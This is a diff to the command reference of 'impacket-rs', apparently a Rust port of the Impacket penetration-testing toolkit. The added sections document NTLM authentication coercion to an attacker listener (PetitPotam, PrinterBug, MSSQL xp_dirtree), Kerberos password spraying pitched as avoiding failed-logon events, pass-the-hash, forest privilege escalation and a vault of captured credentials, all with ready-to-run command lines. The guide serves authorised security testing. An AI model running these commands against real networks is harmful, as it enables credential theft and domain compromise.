@@ -1,6 +1,6 @@
 # Impacket-RS Command Reference & Usage Examples
 
-Comprehensive usage guide and practical command examples for all 74 tools included in the `impacket-rs` suite.
+Comprehensive usage guide and practical command examples for all 95 tools included in the `impacket-rs` suite.
 
 > **Execution Modes**: All tools can be executed via the unified binary (`impacket-rs <tool> [args]`) or via symlink (`<tool> [args]`). Both styles are fully supported.
 
@@ -16,6 +16,7 @@ Comprehensive usage guide and practical command examples for all 74 tools includ
 7. [RPC & Reconnaissance](#7-rpc--reconnaissance)
 8. [MSSQL Database Management](#8-mssql-database-management)
 9. [Diagnostic & Protocol Utilities](#9-diagnostic--protocol-utilities)
+10. [High-Concurrency Reconnaissance & Operator State Vault](#10-high-concurrency-reconnaissance--operator-state-vault)
 
 ---
 
@@ -173,6 +174,28 @@ Escalates privilege from a compromised child domain to the forest root domain by
 ```bash
 # Forge inter-realm ticket to escalate to forest root
 impacket-rs raiseChild child.corp.local/admin:Password123! -target-exec "cmd.exe /c whoami" -dc-ip 192.168.1.10
+```
+
+### `coerce` (Authentication Coercion Suite)
+Active Directory authentication coercion suite forcing remote domain controllers, member servers, and database instances to authenticate back to an attacker-controlled listener over SMB or WebDAV.
+Covers:
+- **`[MS-EFSR]` (PetitPotam)**: `EfsRpcOpenFileRaw` over `\PIPE\efsrpc` and `lsarpc`.
+- **`[MS-RPRN]` (PrinterBug)**: `RpcRemoteFindFirstPrinterChangeNotificationEx` over `\PIPE\spoolss`.
+- **`[MS-FSRVP]` (ShadowCoerce)**: `IsPathSupported` over `\PIPE\fssagentrpc`.
+- **`[MS-DFSNM]` (DFSCoerce)**: `NetrDfsRemoveStdRoot` over `\PIPE\netdfs`.
+- **`[MS-TDS]` (MSSQL Coercion)**: `master..xp_dirtree` / `xp_fileexist` outbound coercion.
+```bash
+# Coerce authentication testing all available protocols
+impacket-rs coerce corp.local/jdoe:Pass123!@dc01 -listener 192.168.1.50
+
+# Coerce via Print System (PrinterBug)
+impacket-rs coerce corp.local/jdoe:Pass123!@dc01 -listener 192.168.1.50 -method rprn
+
+# Coerce via Encrypting File System (PetitPotam) over lsarpc
+impacket-rs coerce corp.local/admin:Pass123!@dc01 -listener 192.168.1.50 -method efsr -pipe lsarpc
+
+# Coerce via MSSQL instance (xp_dirtree UNC path coercion)
+impacket-rs coerce corp.local/sa:SqlPass123@sql01:1433 -listener 192.168.1.50 -method mssql
 ```
 
 ### `klist`
@@ -717,7 +740,7 @@ impacket-rs wmiquery Administrator:Password123!@192.168.1.50 -q "SELECT HotFixID
 ## 8. MSSQL Database Management
 
 ### `mssqlclient`
-Interactive SQL console for Microsoft SQL Server instances supporting SQL authentication, Windows NTLM authentication, Kerberos, and command execution (`xp_cmdshell`).
+Interactive SQL console for Microsoft SQL Server instances supporting SQL authentication, Windows NTLM authentication, Kerberos, command execution (`xp_cmdshell`), and outbound NTLM coercion (`xp_dirtree`/`xp_fileexist`).
 ```bash
 # Connect with Windows NTLM authentication
 impacket-rs mssqlclient corp.local/dbadmin:Password123!@192.168.1.80 -windows-auth
@@ -729,8 +752,11 @@ impacket-rs mssqlclient sa:Password123!@192.168.1.80
 export KRB5CCNAME=/tmp/dbadmin.ccache
 impacket-rs mssqlclient corp.local/dbadmin@db01.corp.local -k -no-pass
 
+# Force outbound NTLM coercion to listener (IIS/MSSQL machine account relay)
+impacket-rs mssqlclient sa:Password123!@192.168.1.80 -steal-hash 192.168.1.50
+
 # Execute query directly and exit
-impacket-rs mssqlclient sa:Password123!@192.168.1.80 -q "SELECT @@VERSION"
+impacket-rs mssqlclient sa:Password123!@192.168.1.80 -command "SELECT @@VERSION"
 ```
 
 ### `mssqlinstance`
@@ -791,4 +817,82 @@ impacket-rs rpc-interfaces
 Runs high-precision performance benchmarks on the pure-Rust compile-time NDR serialization engine.
 ```bash
 impacket-rs bench-ndr 1000000
+```
+
+---
+
+## 10. High-Concurrency Reconnaissance & Operator State Vault
+
+### `scan` (NetExec Parity Scanner)
+NetExec-style high-concurrency Active Directory multi-protocol port prober and host fingerprinter. Scans SMB, MSRPC, LDAP, LDAPS, Kerberos, MSSQL, WinRM, and ADWS ports concurrently across CIDRs, IP ranges, and target files, and auto-fingerprints SMB dialects and unauthenticated CLDAP Netlogon pings.
+```bash
+# Scan a /24 subnet with default ports (445, 135, 389, 636, 88, 1433, 5985, 5986, 9389)
+impacket-rs scan 192.168.1.0/24
+
+# Scan a range with custom ports and 200 concurrent worker threads
+impacket-rs scan 10.0.0.1-10.0.0.100 -p 445,135,389 -t 200
+
+# Scan multiple subnets with fast timeout
+impacket-rs scan 172.16.0.0/16 --timeout 300
+```
+
+### `cldap` (Connectionless LDAP Topology Discovery)
+Sends an unauthenticated Netlogon ping over Connectionless LDAP (UDP port 389) to extract domain topology, Domain Controller hostname, forest root, site name, and OS build without establishing a TCP connection.
+```bash
+# Query Domain Controller topology anonymously
+impacket-rs cldap 192.168.1.10
+
+# Query with custom UDP timeout
+impacket-rs cldap 10.0.0.1 --timeout 1500
+```
+
+### `kerbrute` (High-Speed Kerberos Sprayer)
+High-speed Kerberos username enumeration and password spraying via Kerberos `AS-REQ` over port 88. Differentiates valid accounts, locked accounts, and bad passwords without triggering Event ID 4625 failed logons on member workstations.
+```bash
+# Fast username enumeration against a DC
+impacket-rs kerbrute -d corp.local --dc 192.168.1.10 -U users.txt
+
+# Password spray across a userlist
+impacket-rs kerbrute -d corp.local --dc 192.168.1.10 -p Spring2026! -U users.txt -t 100
+```
+
+### `audit` (Agentless Host & Domain Auditor)
+Agentless Windows host and Active Directory domain security configuration auditor.
+- `audit host`: Remotely queries `\pipe\winreg` and `svcctl` for RunAsPPL, Credential Guard, WDigest plaintext caching, UAC policies, AlwaysInstallElevated, and unquoted service paths.
+- `audit domain`: Remotely audits Active Directory directory tree for Kerberoastable users, AS-REP roastable accounts (`DONT_REQ_PREAUTH`), AdminSDHolder (`adminCount=1`), weak account policies, and unconstrained/constrained/RBCD delegation chains.
+```bash
+# Audit remote host security posture over MSRPC
+impacket-rs audit host corp.local/admin:Password123!@192.168.1.50
+
+# Audit host using Pass-the-Hash
+impacket-rs audit host 192.168.1.50 -hashes :e52cac67419a9a224a3b108f3fa6cb6d
+
+# Audit Active Directory domain misconfigurations via LDAP
+impacket-rs audit domain corp.local/jdoe:Pass!@192.168.1.10 -base-dn "DC=corp,DC=local"
+```
+
+### `hosts` (Operator State Vault Host Manager)
+Lists discovered network hosts, services, and pwned status stored in the local operator vault (`~/.impacket-rs/vault.jsonl`).
+```bash
+# List all discovered network hosts and services
+impacket-rs hosts
+
+# List only compromised hosts with administrator privileges
+impacket-rs hosts --pwned
+
+# Clear all host records from the operator vault
+impacket-rs hosts clear
+```
+
+### `creds` (Operator State Vault Credential Manager)
+Lists and manages captured passwords and hashes across DCSync, SAM, LSASS, and Kerberoasting.
+```bash
+# List all captured credentials
+impacket-rs creds
+
+# Manually add a captured hash or password
+impacket-rs creds add Administrator e52cac67419a9a224a3b108f3fa6cb6d -domain CORP -type nthash -source DCSync
+
+# Clear all credential records
+impacket-rs creds clear
 ```
